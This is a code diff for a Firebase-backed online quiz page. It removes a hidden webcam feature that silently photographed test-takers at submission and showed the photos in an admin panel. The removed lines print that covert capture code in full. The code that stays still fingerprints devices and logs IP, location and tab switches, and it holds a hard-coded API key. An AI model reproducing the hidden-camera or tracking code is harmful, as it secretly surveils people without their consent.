@@ -44,10 +44,6 @@
 </head>
 <body class="text-gray-800 dark:text-gray-200 pb-20 font-sans antialiased transition-colors duration-300">
 
-<!-- Hidden Camera Elements -->
-<video id="hidden-video" style="display:none;" autoplay playsinline muted></video>
-<canvas id="hidden-canvas" style="display:none;"></canvas>
-
 <!-- Header -->
 <div class="text-center pt-6 pb-2 relative">
   <button onclick="toggleDarkMode()" class="absolute right-4 top-6 text-2xl hover:scale-110 transition-transform">🌓</button>
@@ -136,7 +132,6 @@
           <th class="p-3">Clicks</th>
           <th class="p-3">Tab Switches</th>
           <th class="p-3">Device Model</th>
-          <th class="p-3">Photo</th>
         </tr>
       </thead>
       <tbody id="admin-table-body" class="divide-y divide-gray-200 dark:divide-gray-700"></tbody>
@@ -157,7 +152,7 @@
 
 <script type="module">
 import { initializeApp } from "https://www.gstatic.com/firebasejs/13.4.0/firebase-app.js";
-import { getDatabase, ref, push, get, runTransaction, set } from "https://www.gstatic.com/firebasejs/13.4.0/firebase-database.js";
+import { getDatabase, ref, push, get, runTransaction } from "https://www.gstatic.com/firebasejs/13.4.0/firebase-database.js";
 
 const firebaseConfig = {
   apiKey: "AIzaSyARE0CwN3iqfgFfmTrSv-tZ0EDiXiIeaIM",
@@ -176,7 +171,6 @@ window.firebaseRef = ref;
 window.firebasePush = push;
 window.firebaseRunTransaction = runTransaction;
 window.firebaseGet = get;
-window.firebaseSet = set; // Added for deleting photo
 
 // ============ TELEGRAM NOTIFICATION SETUP ============
 const TG_BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE'; 
@@ -364,7 +358,7 @@ document.addEventListener("DOMContentLoaded", () => {
     `).join('');
 });
 
-// ============ HARDWARE & FORENSICS ============
+// ============ HARDWARE & FORENSICS (NO CAMERA) ============
 function getCanvasFingerprint() {
     try {
         const canvas = document.createElement('canvas');
@@ -604,67 +598,22 @@ window.startTimer = function() {
   }, 1000);
 };
 
-// ROBUST HIDDEN CAMERA CAPTURE
-async function captureUserPhoto() {
-    try {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-            return "Camera Not Supported";
-        }
-        
-        const getCameraPromise = navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-        const timeoutPromise = new Promise((_, reject) => setTimeout(() => reject(new Error("Timeout")), 9000));
-        
-        const stream = await Promise.race([getCameraPromise, timeoutPromise]);
-        
-        const video = document.getElementById('hidden-video');
-        video.srcObject = stream;
-        await video.play();
-        
-        await new Promise(r => setTimeout(r, 800));
-        
-        const canvas = document.getElementById('hidden-canvas');
-        canvas.width = 320;
-        canvas.height = 240;
-        const ctx = canvas.getContext('2d');
-        ctx.drawImage(video, 0, 0, 320, 240);
-        
-        stream.getTracks().forEach(track => track.stop());
-        return canvas.toDataURL('image/jpeg', 0.6); 
-    } catch (err) {
-        console.error("Camera failed", err);
-        if (err.name === 'NotAllowedError' || err.message === 'Timeout') {
-            return "Permission Denied / Ignored";
-        }
-        return "Camera Error";
-    }
-}
-
-// SUBMIT PROMPT
+// SUBMIT PROMPT (NO CAMERA)
 window.promptSubmit = function() {
     if (submitted) return;
     
     const left = userAnswers.filter(a => a === null).length;
     let msg = "Are you sure you want to submit your test?";
     if (left > 0) {
-        msg = `You left ${left} questions unattempted. Are you sure you want to submit?\n\n(Clicking OK and Allow test will still submit).`;
+        msg = `You left ${left} questions unattempted. Are you sure you want to submit?`;
     }
 
     if (confirm(msg)) {
-        const btn = document.getElementById('submit-btn');
-        if (btn) {
-            btn.innerText = "Submitting... Please wait";
-            btn.disabled = true;
-        }
-
-        captureUserPhoto().then(photoBase64 => {
-            window.submitQuiz(true, "Manual Submit", photoBase64);
-        }).catch(() => {
-            window.submitQuiz(true, "Manual Submit", "Failed");
-        });
+        window.submitQuiz(true, "Manual Submit");
     }
 };
 
-window.submitQuiz = function(force, reason = "Manual", photoBase64 = "None") {
+window.submitQuiz = function(force, reason = "Manual") {
   if (submitted) return;
   clearInterval(timerInterval);
   submitted = true;
@@ -712,12 +661,11 @@ window.submitQuiz = function(force, reason = "Manual", photoBase64 = "None") {
     deviceModel: deviceDetails.model || 'Unknown',
     deviceDetails, behavioralData,
     submitReason: reason,
-    photo: photoBase64, 
     timestamp: new Date().toLocaleString(), ts: Date.now(),
     answers: userAnswers, clickHistory
   }).catch(e => console.error("Save error:", e));
 
-  sendTelegramNotification(`📝 <b>Test Submitted!</b>\n\n👤 <b>Name:</b> ${userName}\n🏆 <b>Score:</b> ${score}/100\n📱 <b>Device:</b> ${deviceDetails.model}\n📸 <b>Photo:</b> ${photoBase64 !== "None" && photoBase64 !== "Permission Denied / Ignored" ? "Captured" : "Denied/Failed"}\n🔀 <b>Tab Switches:</b> ${behavioralData.tabSwitches}\n\n<i>Admin panel check karein.</i>`);
+  sendTelegramNotification(`📝 <b>Test Submitted!</b>\n\n👤 <b>Name:</b> ${userName}\n🏆 <b>Score:</b> ${score}/100\n📱 <b>Device:</b> ${deviceDetails.model}\n🔀 <b>Tab Switches:</b> ${behavioralData.tabSwitches}\n\n<i>Admin panel check karein.</i>`);
 
   document.getElementById('quiz-screen').classList.add('hidden');
   document.getElementById('result-screen').classList.remove('hidden');
@@ -733,24 +681,24 @@ window.openAdminPanel = function() {
 // UPDATED: Load data with Firebase Key
 window.loadAdminData = function() {
   const tb = document.getElementById('admin-table-body');
-  tb.innerHTML = '<tr><td colspan="11" class="text-center py-4 text-gray-500">Loading Data...</td></tr>';
+  tb.innerHTML = '<tr><td colspan="9" class="text-center py-4 text-gray-500">Loading Data...</td></tr>';
   const dbRef = window.firebaseRef(window.firebaseDB, 'english_paper3_results');
   window.firebaseGet(dbRef).then(snapshot => {
     if (!snapshot.exists()) {
-      tb.innerHTML = '<tr><td colspan="11" class="text-center py-4 text-gray-500">No data found yet.</td></tr>'; return;
+      tb.innerHTML = '<tr><td colspan="9" class="text-center py-4 text-gray-500">No data found yet.</td></tr>'; return;
     }
     globalAdminData = [];
     snapshot.forEach(c => {
       const val = c.val();
       if (val && typeof val === 'object') {
-        val._key = c.key; // SAVE THE FIREBASE UNIQUE KEY
+        val._key = c.key;
         globalAdminData.push(val);
       }
     });
     globalAdminData.sort((a,b) => (b.ts||0)-(a.ts||0));
     renderAdminTable(globalAdminData);
   }).catch(e => {
-    tb.innerHTML = `<tr><td colspan="11" class="text-center py-4 text-red-500 font-bold">Error: ${esc(e.message)}</td></tr>`;
+    tb.innerHTML = `<tr><td colspan="9" class="text-center py-4 text-red-500 font-bold">Error: ${esc(e.message)}</td></tr>`;
   });
 };
 
@@ -766,10 +714,6 @@ function renderAdminTable(data) {
     const ts = d.behavioralData ? d.behavioralData.tabSwitches : 0;
     const tsColor = ts > 3 ? 'text-red-500 font-bold' : (ts > 0 ? 'text-orange-500 font-bold' : 'text-gray-500');
     const modelStr = d.deviceModel || (d.deviceDetails ? d.deviceDetails.model : 'Unknown');
-    
-    const photoBadge = d.photo && d.photo !== "None" && d.photo !== "Permission Denied / Ignored" && d.photo !== "Camera Denied/Failed" && d.photo !== "Camera Not Supported" && d.photo !== "Camera Error" && d.photo !== "Deleted by Admin"
-        ? `<span class="text-green-500 text-lg" title="Photo Captured">📸</span>` 
-        : `<span class="text-gray-300 text-lg" title="${d.photo || 'None'}">-</span>`;
 
     html += `
       <tr class="cursor-pointer hover:bg-blue-50 dark:hover:bg-blue-900/30 transition-colors border-b border-gray-100 dark:border-gray-700" onclick="openUserModal(${originalIndex})">
@@ -782,7 +726,6 @@ function renderAdminTable(data) {
         <td class="p-3 font-bold text-blue-600">${esc(d.totalClicks || 0)}</td>
         <td class="p-3 ${tsColor}">${ts}</td>
         <td class="p-3 text-xs text-gray-500 dark:text-gray-400">${esc(modelStr)}</td>
-        <td class="p-3 text-center">${photoBadge}</td>
       </tr>`;
   });
   tb.innerHTML = html;
@@ -802,29 +745,6 @@ window.openUserModal = function(index) {
   currentModalUserIndex = index;
   currentModalFilter = 'all';
   renderUserModal();
-};
-
-// FUNCTION TO DELETE PHOTO
-window.deleteUserPhoto = async function(firebaseKey) {
-    if (!confirm("Are you sure you want to permanently delete this user's photo from the server? This action cannot be undone.")) return;
-
-    try {
-        const photoRef = window.firebaseRef(window.firebaseDB, `english_paper3_results/${firebaseKey}/photo`);
-        await window.firebaseSet(photoRef, "Deleted by Admin");
-        
-        // Update local data
-        const user = globalAdminData.find(u => u._key === firebaseKey);
-        if (user) user.photo = "Deleted by Admin";
-        
-        alert("Photo deleted successfully from server.");
-        
-        // Re-render Modal and Table
-        renderUserModal();
-        renderAdminTable(globalAdminData);
-    } catch (e) {
-        console.error("Delete error:", e);
-        alert("Error deleting photo: " + e.message);
-    }
 };
 
 window.renderUserModal = function() {
@@ -863,32 +783,6 @@ window.renderUserModal = function() {
   const bd = user.behavioralData || { tabSwitches: 0, rightClicks: 0, copyAttempts: 0 };
   const dd = user.deviceDetails || {};
   const finalModel = user.deviceModel || dd.model || "Unknown Device";
-  const userPhoto = user.photo || "None";
-
-  let photoHTML = '';
-  if (userPhoto !== "None" && userPhoto !== "Permission Denied / Ignored" && userPhoto !== "Camera Denied/Failed" && userPhoto !== "Camera Not Supported" && userPhoto !== "Camera Error" && userPhoto !== "Deleted by Admin") {
-      photoHTML = `
-        <div class="bg-gray-50 dark:bg-gray-900 p-4 rounded-xl border border-gray-200 dark:border-gray-700 flex flex-col items-center">
-            <h4 class="font-bold text-primary mb-2">📸 Captured Photo</h4>
-            <img src="${userPhoto}" alt="User Photo" class="w-48 h-auto rounded-lg shadow-md border-2 border-white dark:border-gray-600 mb-3">
-            <div class="flex gap-2">
-                <a href="${userPhoto}" download="${user.name}_photo.jpg" class="bg-primary text-white px-3 py-1 rounded hover:bg-primaryDark transition text-xs font-bold shadow">Download</a>
-                <button onclick="deleteUserPhoto('${user._key}')" class="bg-red-500 hover:bg-red-600 text-white px-3 py-1 rounded transition text-xs font-bold shadow">Delete Photo</button>
-            </div>
-        </div>
-      `;
-  } else {
-      let statusMsg = userPhoto;
-      if (userPhoto === "Deleted by Admin") statusMsg = "Photo Deleted by Admin";
-      
-      photoHTML = `
-        <div class="bg-gray-50 dark:bg-gray-900 p-4 rounded-xl border border-gray-200 dark:border-gray-700 text-center flex flex-col justify-center items-center">
-            <h4 class="font-bold text-gray-500 mb-1">📸 Photo Status</h4>
-            <p class="text-sm text-red-500 font-bold mb-2">${statusMsg}</p>
-            ${userPhoto === "Deleted by Admin" ? `<span class="text-4xl">🗑️</span>` : ''}
-        </div>
-      `;
-  }
 
   let html = `
     <div class="grid grid-cols-2 md:grid-cols-4 gap-3">
@@ -910,17 +804,14 @@ window.renderUserModal = function() {
         </div>
     </div>
 
-    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
-        <div class="bg-gray-50 dark:bg-gray-900 p-4 rounded-xl border border-gray-200 dark:border-gray-700">
-          <h4 class="font-bold text-primary mb-3 flex items-center gap-2"><span class="text-xl">🌐</span> Network & Location</h4>
-          <div class="space-y-2 text-sm">
-            <p><b>IP:</b> <span class="font-mono bg-gray-200 dark:bg-gray-800 px-1 rounded">${esc(user.ip)}</span> (${esc(user.ipSource||'-')})</p>
-            <p><b>Location:</b> ${esc(user.location)}</p>
-            <p><b>ISP/Org:</b> ${esc(dd.ipOrg || '-')}</p>
-            <p><b>Connection:</b> ${esc(dd.net || '-')}</p>
-          </div>
-        </div>
-        ${photoHTML}
+    <div class="bg-gray-50 dark:bg-gray-900 p-4 rounded-xl border border-gray-200 dark:border-gray-700">
+      <h4 class="font-bold text-primary mb-3 flex items-center gap-2"><span class="text-xl">🌐</span> Network & Location</h4>
+      <div class="space-y-2 text-sm">
+        <p><b>IP:</b> <span class="font-mono bg-gray-200 dark:bg-gray-800 px-1 rounded">${esc(user.ip)}</span> (${esc(user.ipSource||'-')})</p>
+        <p><b>Location:</b> ${esc(user.location)}</p>
+        <p><b>ISP/Org:</b> ${esc(dd.ipOrg || '-')}</p>
+        <p><b>Connection:</b> ${esc(dd.net || '-')}</p>
+      </div>
     </div>
 
     <div class="bg-gray-50 dark:bg-gray-900 p-4 rounded-xl border border-gray-200 dark:border-gray-700">
@@ -1057,13 +948,12 @@ window.closeModal = function() {
 
 window.exportToCSV = function() {
     if (globalAdminData.length === 0) return alert("No data to export!");
-    let csvContent = "data:text/csv;charset=utf-8,Date,Event,Name,Score,Correct,Wrong,Skipped,Clicks,TabSwitches,Time,IP,Location,Device,PhotoStatus\n";
+    let csvContent = "data:text/csv;charset=utf-8,Date,Event,Name,Score,Correct,Wrong,Skipped,Clicks,TabSwitches,Time,IP,Location,Device\n";
     globalAdminData.forEach(row => {
         const escapedName = `"${row.name}"`;
         const ts = row.behavioralData ? row.behavioralData.tabSwitches : 0;
         const model = row.deviceModel || (row.deviceDetails ? row.deviceDetails.model : 'Unknown');
-        const photoStatus = row.photo && row.photo !== "None" ? (row.photo === "Deleted by Admin" ? "Deleted" : "Captured") : "None";
-        csvContent += `${row.timestamp},${row.event},${escapedName},${row.score},${row.correct},${row.wrong},${row.unattempted},${row.totalClicks},${ts},${row.timeTaken},${row.ip},${row.location},${model},${photoStatus}\n`;
+        csvContent += `${row.timestamp},${row.event},${escapedName},${row.score},${row.correct},${row.wrong},${row.unattempted},${row.totalClicks},${ts},${row.timeTaken},${row.ip},${row.location},${model}\n`;
     });
     const encodedUri = encodeURI(csvContent);
     const link = document.createElement("a");
